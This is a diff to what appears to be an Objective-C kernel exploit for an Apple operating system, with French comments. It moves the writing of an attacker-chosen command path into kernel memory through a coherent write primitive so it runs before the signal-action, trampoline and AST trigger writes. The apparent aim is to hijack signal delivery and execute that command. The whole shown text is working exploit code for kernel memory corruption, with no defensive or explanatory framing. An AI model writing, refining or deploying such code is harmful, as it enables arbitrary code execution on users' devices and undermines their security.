@@ -3030,10 +3030,42 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     bAst, q0, q1, intact, payloadAddr, systemAddr, s42]];
             }
 
+            // ---------- 4c) charge utile coherente (sW) ----------
+            // v255: le sW (quiesce+retry) assure la coherence CPU-DMA
+            // pour la charge utile.  Il DOIT tourner AVANT les champs
+            // permanents (step 5) : le quiesce draine la session ANE et
+            // annulerait des sWb en vol.
+            static const char kV248Mark[] = "V248_OFFSET_OK!";
+            const char *cmd = trampSelftest
+                ? kV248Mark : cmdPath.fileSystemRepresentation;
+            size_t cmdLen = strlen(cmd);
+            int nq = (int)((cmdLen + 1 + 7) / 8);
+            if (trampExit) { nq = 0; nCopies = 0; }
+            else if (trampSelftest) { nq = 2; nCopies = 1; }
+            else if (nq > 11) nq = 11;
+            uint64_t payload[32];
+            memset(payload, 0, sizeof(payload));
+            for (int c = 0; c < nCopies; c++) {
+                memcpy(payload + c * nq, cmd, cmdLen);
+            }
+            int total = nq * nCopies;
+            int wP = 0;
+            if (canInject && total > 0) {
+                for (int k = 0; k < total; k++) {
+                    if (sW(bSaved + 0x98 + (uint64_t)k * 8,
+                           payload[k]) == KRWStatusOK) {
+                        wP++;
+                    }
+                }
+                s42 += total;
+            }
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S42_PAYLOAD charge=%d/%d q=%d q0=%#llx "
+                @"q1=%#llx ops=%d",
+                wP, total, nq, payload[0], payload[1], s42]];
+
             // ---------- 5) les champs permanents ----------
-            // Le niveau PROCESSUS d'abord, puis ps_sigact/ps_trampact, puis le
-            // masque du fil.  Aucun n'est destructeur pour la charge utile :
-            // ils sont ecrits AVANT la rafale.
+            // sWb uniquement : aucun quiesce entre elles et les triggers.
             int wProc = 0, wTramp = -1, wAct = -1, wMasq = -1;
             if (canInject && !trampSelftest) {
                 uint64_t n548 = 0, n550 = 0;
@@ -3065,44 +3097,15 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 canInject = NO;
             }
 
-            // ---------- 6) la rafale ----------
-            // Un seul quiesce, puis la charge utile et le declencheur a la
-            // suite : ~25 ms par ecriture, fenetre ~150 ms au lieu de ~20 s.
-            // La commande est ecrite DEUX fois (neon+16 et neon+32) : elle
-            // atterrit en ns+0 et ns+16, donc une des copies est a coup sur a
-            // l'adresse passee dans x0 (frameSP + 0x1c0), que le noyau copie
-            // q[0] vers ns+0 (mesure du fork) ou l'etat entier (en-tete
-            // compris) vers ns+0.
-            static const char kV248Mark[] = "V248_OFFSET_OK!";
-            const char *cmd = trampSelftest
-                ? kV248Mark : cmdPath.fileSystemRepresentation;
-            size_t cmdLen = strlen(cmd);
-            int nq = (int)((cmdLen + 1 + 7) / 8);
-            if (trampExit) { nq = 0; nCopies = 0; }
-            else if (trampSelftest) { nq = 2; nCopies = 1; }
-            else if (nq > 11) nq = 11;      // 88 octets : x[18..28]
-            uint64_t payload[32];
-            memset(payload, 0, sizeof(payload));
-            for (int c = 0; c < nCopies; c++) {
-                memcpy(payload + c * nq, cmd, cmdLen);
-            }
-            int total = nq * nCopies;
-            int wP = 0, wS = -1, wA = -1;
+            // ---------- 6) les declencheurs ----------
+            // v255: la charge utile est deja ecrite (step 4c, sW coherent).
+            // Ici on ne pose que le bit siglist et le AST, via sWb (rapide,
+            // pas de quiesce — le template F2-B est charge depuis le sW).
+            int wS = -1, wA = -1;
             if (canInject) {
-                // v254: payload via sW (coherent — quiesce+retry) so the
-                // CPU sees the string when the kernel copies it to the
-                // signal frame.  sWb (DMA-only) left zeros in CPU cache.
-                // Triggers via sWb: the template is reloaded after sW.
-                for (int k = 0; k < total; k++) {
-                    if (sW(bSaved + 0x98 + (uint64_t)k * 8,
-                           payload[k]) ==
-                        KRWStatusOK) {
-                        wP++;
-                    }
-                }
                 wS = sWb(bU + 0xf0, sigWord | bitw);
                 wA = sWb(bTh + 0x430, bAst | (astBSD << 32));
-                s42 += total + 2;
+                s42 += 2;
                 [self writeRunLog:[NSString stringWithFormat:
                     @"S42_RAFALE charge=%d/%d copies=%d q=%d sig=%d ast=%d "
                     @"q0=%#llx q1=%#llx adresse=%#llx trampoline=%s ops=%d",
